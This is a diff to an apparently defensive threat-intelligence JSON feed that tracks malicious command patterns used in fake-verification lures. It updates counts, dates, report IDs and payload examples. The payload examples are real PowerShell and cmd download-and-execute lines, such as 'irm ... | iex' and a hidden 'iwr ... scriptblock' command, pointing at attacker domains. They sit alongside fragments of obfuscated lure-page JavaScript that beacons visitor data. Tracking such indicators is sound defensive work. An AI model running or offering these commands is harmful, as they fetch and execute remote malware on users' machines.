@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 21,
-    "ReportCount": 21,
+    "DistinctPayloadCount": 22,
+    "ReportCount": 22,
     "FirstSeen": "2026-12-01T01:22:16.837000+00:00",
-    "LastSeen": "2026-12-02T15:04:43.504000+00:00",
+    "LastSeen": "2026-12-07T23:05:25.432000+00:00",
     "ReportIds": [
       "cmx40i43w0c860omlg35c75eo",
       "cmx42b89a0c9h0omlgc63srz2",
@@ -26,7 +26,8 @@
       "cmx695fsj0ats0oml527ogzff",
       "cmx696byt0awm0omlf5vmiwhz",
       "cmx696cys0awx0omlmpsn6em7",
-      "cmx69bmwg0b1n0omlgc5bu5ue"
+      "cmx69bmwg0b1n0omlgc5bu5ue",
+      "cmxdvp2sz023i0oml1yuppxyx"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/4f8fe70655057b65'|iex;",
@@ -34,6 +35,7 @@
       "irm 'browse-gh-codes.beer/b8a71de1879f252b'|iex;",
       "irm 'browse-gh-codes.beer/d09ec5f7a0c07923'|iex;",
       "irm 'browse-gh-codes.beer/d5cb55f30c0592e6'|iex;",
+      "irm 'browse-gh-codes.beer/e0c1a73f8dde3c08'|iex;",
       "irm 'browse-gh-codes.beer/ed6b5f0f3118d9a0'|iex;",
       "irm 'browse-gh-codes.beer/f65e7695e1be90ed'|iex;",
       "irm 'codes-veri.beer/2f352e752a80f71f'|iex;",
@@ -125,18 +127,20 @@
   },
   {
     "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 4,
-    "ReportCount": 4,
+    "DistinctPayloadCount": 5,
+    "ReportCount": 5,
     "FirstSeen": "2026-12-02T16:02:11.534000+00:00",
-    "LastSeen": "2026-12-07T22:54:23.633000+00:00",
+    "LastSeen": "2026-12-07T23:15:36.572000+00:00",
     "ReportIds": [
       "cmx6bdjf70bi80omldzeyy6yo",
       "cmx6ue3na0dfo0omlxg47ig2w",
       "cmxdngyw601ew0omlyaz4nji4",
-      "cmxdvawcq01qh0omlx3tz4463"
+      "cmxdvawcq01qh0omlx3tz4463",
+      "cmxdw26cr024o0omle0ubevga"
     ],
     "PayloadExamples": [
       "irm 'https://cloudfire[.]cfd/CdnEyzQbCa30qj3J=fdf0550e63c5209a' | iex;",
+      "irm 'https://cloudfire[.]cfd/E4hhntwoajSTjoCw=b09b184a25e0c990' | iex;",
       "irm 'https://fauilinga[.]icu/nMP04VDTKBsFu-7r=333c1f1e24381303' | iex;",
       "irm 'https://fauilinga[.]icu/z56eN_xVVfGrxdn6=35bfd803957cf1df' | iex;",
       "irm 'https://prediyama[.]icu/JNqAqq-Zt8m1Raf3=30e24f3aae2b29a7' | iex;"
@@ -145,9 +149,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 3,
-    "ReportCount": 193,
+    "ReportCount": 194,
     "FirstSeen": "2026-12-01T16:57:30.819000+00:00",
-    "LastSeen": "2026-12-07T22:39:54.898000+00:00",
+    "LastSeen": "2026-12-07T23:04:04.573000+00:00",
     "ReportIds": [
       "cmx4xwtx101rt0omlt2kxoc9j",
       "cmx528h9p01sz0omlbgs16gna",
@@ -341,7 +345,8 @@
       "cmxdeqjm4004k0omlqvpskf8s",
       "cmxdfg73v00350omldrujve66",
       "cmxdfgig8003z0omlsxow18r9",
-      "cmxdus9u101lz0oml97b384fp"
+      "cmxdus9u101lz0oml97b384fp",
+      "cmxdvncfo02270omlsdkaabms"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
@@ -352,9 +357,9 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 12,
+    "ReportCount": 14,
     "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-07T22:55:35.736000+00:00",
+    "LastSeen": "2026-12-07T23:18:58.190000+00:00",
     "ReportIds": [
       "cmx5luhdq09vn0omlx41u0p3g",
       "cmx5vvpw10a7s0omlyu7z2j38",
@@ -367,26 +372,13 @@
       "cmxduslyl01mu0omljfc9l4fu",
       "cmxdvaxc701qk0oml1vuhjn6w",
       "cmxdvaz0u01r10omlx5o62cr8",
-      "cmxdvcfs501w00omlt2h0i1gl"
+      "cmxdvcfs501w00omlt2h0i1gl",
+      "cmxdw2b6h025i0omlosxczp8z",
+      "cmxdw6hx3027w0omlwz4yslb6"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
       "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
-    ]
-  },
-  {
-    "Pattern": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 2,
-    "FirstSeen": "2026-11-30T23:04:58.337000+00:00",
-    "LastSeen": "2026-12-01T00:21:19.585000+00:00",
-    "ReportIds": [
-      "cmx3vlj8i0c2s0omlhc8zdrqp",
-      "cmx3ybq5c0c6p0oml8qpq57n0"
-    ],
-    "PayloadExamples": [
-      "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/4fb43b3d0ad24e7f -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e",
-      "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/952c6be8558021d9 -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e"
     ]
   },
   {
@@ -698,6 +690,19 @@
     ],
     "PayloadExamples": [
       "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/sCneA';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i"
+    ]
+  },
+  {
+    "Pattern": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-01T00:21:19.585000+00:00",
+    "LastSeen": "2026-12-01T00:21:19.585000+00:00",
+    "ReportIds": [
+      "cmx3ybq5c0c6p0oml8qpq57n0"
+    ],
+    "PayloadExamples": [
+      "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/952c6be8558021d9 -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e"
     ]
   },
   {
